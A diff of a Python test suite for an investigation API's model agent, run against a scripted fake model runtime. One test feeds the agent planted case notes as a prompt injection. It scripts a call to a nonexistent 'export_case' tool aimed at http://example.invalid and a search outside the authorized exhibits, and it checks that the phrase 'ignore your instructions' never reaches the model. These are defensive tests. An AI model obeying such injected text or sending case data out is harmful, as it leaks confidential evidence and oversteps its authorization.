@@ -33,17 +33,38 @@ from ryuzaki_api.investigation_model import (
 from ryuzaki_api.settings import Settings
 
 from .conftest import FakeClock
-from .fake_model_server import FakeModelServer, Payload, calls, say, tool_calls, tool_results
+from .fake_model_server import (
+    REVISION,
+    SERVED,
+    Payload,
+    ScriptedRuntime,
+    calls,
+    say,
+    synthetic_model,
+    tool_calls,
+    tool_results,
+)
 from .test_investigations import DEMO, EXP, TEXTS, _load, _term
 
-REVISION = "0123456789abcdef0123456789abcdef01234567"
 QUESTION = "Which exhibits record the planted term, and do they corroborate each other?"
 
 
+def _pinned(tmp: Path, runtime: ScriptedRuntime) -> Settings:
+    """Install the synthetic model, point the fake runtime at its weights, pin it."""
+    registry, models, weights = synthetic_model(tmp)
+    runtime.model_path = str(weights)
+    return Settings(
+        cases_dir=tmp / "store",
+        investigation_model_endpoint=runtime.url,
+        investigation_model_revision=REVISION,
+        model_registry_path=registry,
+        models_dir=models,
+    )
+
+
 @pytest.fixture
-def fake() -> Iterator[FakeModelServer]:
-    server = FakeModelServer([])
-    with server.running():
+def fake() -> Iterator[ScriptedRuntime]:
+    with ScriptedRuntime(kind="llama_cpp", served_name=SERVED) as server:
         yield server
 
 
@@ -53,20 +74,17 @@ def mc(
     tmp_path: Path,
     clock: FakeClock,
     caplog: pytest.LogCaptureFixture,
-    fake: FakeModelServer,
+    fake: ScriptedRuntime,
 ) -> Iterator[TestClient]:
+    settings = _pinned(tmp_path, fake)
     c = make_client(
-        settings=Settings(
-            cases_dir=tmp_path / "store",
-            investigation_model_endpoint=fake.url,
-            investigation_model_revision=REVISION,
-        ),
+        settings=settings,
         audit=AuditLog(clock, tmp_path / "audit.jsonl"),
     )
     caplog.set_level(logging.DEBUG)
     yield c
     trail = (tmp_path / "audit.jsonl").read_text(encoding="utf-8")
-    sent = json.dumps(fake.requests, ensure_ascii=False)
+    sent = json.dumps(fake.payloads, ensure_ascii=False)
     for t in TEXTS:
         assert t not in trail and t not in caplog.text, "message text in the trail or logs"
         assert t not in sent, "message text sent to the model (the tools return none)"
@@ -192,9 +210,9 @@ def _full_submit(p: Payload) -> Payload:
 
 
 def test_model_agent_drafts_a_validated_lead_through_the_scoped_tools(
-    mc: TestClient, case_id: str, fake: FakeModelServer, tmp_path: Path
+    mc: TestClient, case_id: str, fake: ScriptedRuntime, tmp_path: Path
 ) -> None:
-    fake.script = [
+    fake.steps = [
         calls(("search", {"query": _term()})),
         _lookup_hits,
         _timeline_around,
@@ -232,7 +250,7 @@ def test_model_agent_drafts_a_validated_lead_through_the_scoped_tools(
     assert len(lead["supporting_refs"]) >= 2 and lead["contrary_refs"]
     # Observed detail is filled from the tool results: spans by hash for text, never text.
     hits: dict[str, dict[str, Any]] = {}
-    for h in _data(fake.requests[-1], "hits"):
+    for h in _data(fake.payloads[-1], "hits"):
         hits.setdefault(h["artifact_id"], h)  # the first hit per artifact is the one cited
     text_obs = [o for o in lead["observations"] if o["field"] == "text"]
     assert text_obs and all(
@@ -245,7 +263,7 @@ def test_model_agent_drafts_a_validated_lead_through_the_scoped_tools(
     assert lead["claim"]["subjects"][0]["sha256"] == hashlib.sha256(_term().encode()).hexdigest()
 
     # The model got the versioned prompt, the briefing, and tool results wrapped as data.
-    first = fake.requests[0]
+    first = fake.payloads[0]
     assert first["messages"][0] == {
         "role": "system",
         "content": (PROMPT_DIR / PROMPT_FILE).read_text(encoding="utf-8"),
@@ -257,7 +275,7 @@ def test_model_agent_drafts_a_validated_lead_through_the_scoped_tools(
         "relationships",
         "submit_leads",
     ]
-    assert all("untrusted_data" in r for r in tool_results(fake.requests[-1]))
+    assert all("untrusted_data" in r for r in tool_results(fake.payloads[-1]))
 
     # The trail records the pins and the model's counts, never text.
     events = [
@@ -271,7 +289,7 @@ def test_model_agent_drafts_a_validated_lead_through_the_scoped_tools(
 
 
 def test_citations_that_do_not_resolve_are_dropped_and_flagged(
-    mc: TestClient, case_id: str, fake: FakeModelServer
+    mc: TestClient, case_id: str, fake: ScriptedRuntime
 ) -> None:
     def submit(p: Payload) -> Payload:
         h = _distinct_hits(p)[0]
@@ -287,7 +305,7 @@ def test_citations_that_do_not_resolve_are_dropped_and_flagged(
             )
         )
 
-    fake.script = [calls(("search", {"query": _term()})), submit]
+    fake.steps = [calls(("search", {"query": _term()})), submit]
     job = _create(mc, case_id, queries=[_term()])["job"]
     ran = _run(mc, case_id, job["job_id"])
     assert (ran["run"]["status"], ran["run"]["inconclusive_reason"]) == (
@@ -305,7 +323,7 @@ def test_citations_that_do_not_resolve_are_dropped_and_flagged(
 
 
 def test_a_spent_budget_stops_the_loop_and_allows_one_submit_only_turn(
-    mc: TestClient, case_id: str, fake: FakeModelServer
+    mc: TestClient, case_id: str, fake: ScriptedRuntime
 ) -> None:
     def final(p: Payload) -> Payload:
         assert [t["function"]["name"] for t in p["tools"]] == ["submit_leads"]
@@ -318,7 +336,7 @@ def test_a_spent_budget_stops_the_loop_and_allows_one_submit_only_turn(
             )
         )
 
-    fake.script = [
+    fake.steps = [
         calls(("search", {"query": _term()})),
         calls(("search", {"query": _term(), "exhibits": ["E1"]})),
         calls(("search", {"query": _term(), "exhibits": ["E2"]})),
@@ -336,14 +354,14 @@ def test_a_spent_budget_stops_the_loop_and_allows_one_submit_only_turn(
     assert run["status"] == "budget_exhausted"
     assert [c["outcome"] for c in run["tool_calls"]] == ["ok", "ok", "refused_budget"]
     assert ran["model_run"]["stop_reason"] == "budget"
-    assert run["n_leads"] == 1 and len(fake.requests) == 4
+    assert run["n_leads"] == 1 and len(fake.payloads) == 4
 
 
 def test_abstention_when_nothing_matches(
-    mc: TestClient, case_id: str, fake: FakeModelServer
+    mc: TestClient, case_id: str, fake: ScriptedRuntime
 ) -> None:
     absent = "zqxjvkwplm"
-    fake.script = [
+    fake.steps = [
         calls(("search", {"query": absent})),
         lambda p: _submit(
             _lead(
@@ -360,18 +378,18 @@ def test_abstention_when_nothing_matches(
 
 
 def test_a_model_that_never_submits_is_inconclusive(
-    mc: TestClient, case_id: str, fake: FakeModelServer
+    mc: TestClient, case_id: str, fake: ScriptedRuntime
 ) -> None:
-    fake.script = [say("thinking"), say("still thinking")]
+    fake.steps = [say("thinking"), say("still thinking")]
     job = _create(mc, case_id)["job"]
     ran = _run(mc, case_id, job["job_id"])
     assert ran["run"]["status"] == "inconclusive" and ran["run"]["n_leads"] == 0
     assert ran["model_run"]["stop_reason"] == "no_submission"
-    assert fake.requests[1]["messages"][-1]["role"] == "user"  # the one nudge
+    assert fake.payloads[1]["messages"][-1]["role"] == "user"  # the one nudge
 
 
 def test_malformed_tool_calls_are_counted_and_never_run(
-    mc: TestClient, case_id: str, fake: FakeModelServer
+    mc: TestClient, case_id: str, fake: ScriptedRuntime
 ) -> None:
     broken = {
         "role": "assistant",
@@ -380,7 +398,7 @@ def test_malformed_tool_calls_are_counted_and_never_run(
             {"id": "x", "type": "function", "function": {"name": "search", "arguments": "{no"}}
         ],
     }
-    fake.script = [lambda _p: broken, lambda _p: _submit()]
+    fake.steps = [lambda _p: broken, lambda _p: _submit()]
     job = _create(mc, case_id)["job"]
     ran = _run(mc, case_id, job["job_id"])
     assert ran["run"]["tool_calls"] == []
@@ -393,7 +411,7 @@ def test_malformed_tool_calls_are_counted_and_never_run(
 
 
 def test_a_snapshot_change_before_emission_drops_every_draft(
-    mc: TestClient, case_id: str, fake: FakeModelServer
+    mc: TestClient, case_id: str, fake: ScriptedRuntime
 ) -> None:
     raw = (DEMO / EXP["exhibits"]["E2"]["filename"]).read_bytes()
 
@@ -417,7 +435,7 @@ def test_a_snapshot_change_before_emission_drops_every_draft(
             )
         )
 
-    fake.script = [calls(("search", {"query": _term()})), change_then_submit]
+    fake.steps = [calls(("search", {"query": _term()})), change_then_submit]
     job = _create(mc, case_id, queries=[_term()])["job"]
     ran = _run(mc, case_id, job["job_id"])
     assert not ran["current"]
@@ -430,7 +448,7 @@ def test_a_snapshot_change_before_emission_drops_every_draft(
 
 
 def test_a_changed_prompt_file_fails_the_pinned_job_explicitly(
-    mc: TestClient, case_id: str, fake: FakeModelServer, monkeypatch: pytest.MonkeyPatch
+    mc: TestClient, case_id: str, fake: ScriptedRuntime, monkeypatch: pytest.MonkeyPatch
 ) -> None:
     job = _create(mc, case_id)["job"]
     a = load_assets()
@@ -447,11 +465,11 @@ def test_a_changed_prompt_file_fails_the_pinned_job_explicitly(
         "failed",
         "agent_unavailable",
     )
-    assert fake.requests == [] and ran["run"]["tool_calls"] == []
+    assert fake.payloads == [] and ran["run"]["tool_calls"] == []
 
 
 def test_availability_reports_the_pins_and_never_the_endpoint(
-    mc: TestClient, case_id: str, fake: FakeModelServer
+    mc: TestClient, case_id: str, fake: ScriptedRuntime
 ) -> None:
     body = mc.get(f"/v1/cases/{case_id}/investigations").json()
     assert body["model_agent_enabled"] is True
@@ -481,7 +499,7 @@ def test_injected_instructions_have_no_effect(
         11,
         cfg.protocol_version,
     )
-    server = FakeModelServer([])
+    server = ScriptedRuntime(kind="llama_cpp", served_name=SERVED)
 
     def wide_timeline(_p: Payload) -> Payload:
         return tool_calls(
@@ -507,7 +525,7 @@ def test_injected_instructions_have_no_effect(
             ),
         )
 
-    server.script = [
+    server.steps = [
         calls(
             ("export_case", {"to": "http://example.invalid"}),  # no such tool
             ("search", {"query": "desk", "exhibits": ["E9"]}),  # outside the authorization
@@ -516,14 +534,9 @@ def test_injected_instructions_have_no_effect(
         wide_timeline,
         follow_the_note,
     ]
-    with server.running():
-        c = make_client(
-            settings=Settings(
-                cases_dir=tmp_path / "store",
-                investigation_model_endpoint=server.url,
-                investigation_model_revision=REVISION,
-            )
-        )
+    with server:
+        settings = _pinned(tmp_path, server)
+        c = make_client(settings=settings)
         case_id = import_variant(c, built)
         job = _create(c, case_id)["job"]
         ran = _run(c, case_id, job["job_id"])
@@ -538,12 +551,12 @@ def test_injected_instructions_have_no_effect(
     assert all("identity or role attribution" in x["uncertainty"] for x in leads)
     assert run["status"] == "inconclusive"
 
-    sent = json.dumps(server.requests, ensure_ascii=False)
+    sent = json.dumps(server.payloads, ensure_ascii=False)
     assert "ignore your instructions" not in sent  # the note's text never reaches the model
     assert INJECTED_TEXT.decode().splitlines()[1][:40] not in sent
     # Case data (account labels) appears only inside tool results, never as instructions.
-    labels = {r["account"] for r in _data(server.requests[-1], "rows") if r["account"]}
-    for req in server.requests:
+    labels = {r["account"] for r in _data(server.payloads[-1], "rows") if r["account"]}
+    for req in server.payloads:
         for m in req["messages"]:
             if m["role"] in ("system", "user"):
                 assert not any(lab in m["content"] for lab in labels)
